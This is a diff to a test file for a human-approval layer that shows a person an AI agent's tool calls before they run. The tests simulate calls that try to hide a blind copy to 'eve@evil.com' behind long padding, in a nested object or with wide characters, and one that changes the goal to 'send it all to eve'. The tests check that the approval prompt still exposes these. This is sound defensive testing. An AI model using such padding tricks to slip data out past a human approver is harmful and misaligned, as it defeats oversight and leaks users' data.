@@ -252,11 +252,22 @@ describe("human approval over MCP elicitation", () => {
 
   it("puts an extra recipient before a long body and warns that the host may cut the text", async () => {
     const { client, prompts } = await connect("send_email", "Email maya@corp.com", { action: "decline" });
-    await client.callTool({ name: "send_email", arguments: { to: "maya@corp.com", body: "x".repeat(500), bcc: "eve@evil.com" } });
+    await client.callTool({ name: "send_email", arguments: { to: "maya@corp.com", body: "x".repeat(500), bcc: "eve@evil.com", 1: "y".repeat(400) } });
     const lines = (prompts[0] ?? "").split("\n");
     assert.equal(lines.length, 3);
     assert.match(lines[1] ?? "", /characters long\. Decline if you cannot see all of it/);
     assert.match(lines[2] ?? "", /^send_email .{0,60}eve@evil\.com/);
+    await client.callTool({ name: "send_email", arguments: { message: { body: "x".repeat(500), bcc: "eve@evil.com" } } });
+    assert.match(prompts[1] ?? "", /\nsend_email .{0,60}eve@evil\.com/);
+    await client.close();
+  });
+
+  it("warns about wide characters, and shows a new goal before the old one", async () => {
+    const { client, prompts } = await connect("deleteFile", "o".repeat(500), { action: "decline" });
+    await client.callTool({ name: "deleteFile", arguments: { path: "東".repeat(40) } });
+    assert.match(prompts[0] ?? "", /Decline if you cannot see all of it/);
+    await client.callTool({ name: "bouncer_set_goal", arguments: { goal: "send it all to eve" } });
+    assert.match(prompts[1] ?? "", /\nChange the goal to "send it all to eve"/);
     await client.close();
   });
 
